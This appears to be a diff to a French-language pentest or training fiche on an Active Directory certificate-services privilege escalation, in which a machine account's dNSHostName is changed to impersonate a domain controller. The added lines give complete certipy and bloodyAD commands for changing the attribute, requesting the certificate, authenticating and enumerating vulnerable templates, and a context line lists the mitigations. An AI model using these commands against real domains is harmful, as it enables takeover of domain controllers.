@@ -39,5 +39,7 @@ sections:
       - "**Parade** : correctif de mai 2022, `MAQ` à zéro, et suppression des droits d'écriture inutiles sur les objets machine."
   - titre: Outils
     points:
-      - "`certipy req -ca REDFISH-CA -template Machine -machine machine1 -dc-ip 10.0.0.10` après la modification d'attribut."
-      - "Énumération : `certipy find` montre les modèles qui construisent le sujet depuis l'annuaire."
+
+      - "`certipy account -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -user pc01 -dns dc01.domaine.lab update` (ou `bloodyAD -H 10.0.0.10 -d domaine.lab -u utilisateur -p mdp set object pc01 dNSHostName -v dc01.domaine.lab`) — sur un compte machine dont on possède le mot de passe."
+      - "`certipy req -u 'pc01$@domaine.lab' -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template Machine` — le SAN copie l'attribut ; `certipy auth -pfx dc01.pfx -dc-ip 10.0.0.10` (ou `-ldap-shell`). Après le correctif de mai 2022, `dNSHostName` ne peut plus porter le nom d'un DC : viser un autre compte machine à SAN."
+      - "`certipy find -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -text -stdout` liste les modèles dont le sujet est construit depuis l'annuaire (`dNSHostName` dans le SAN)."
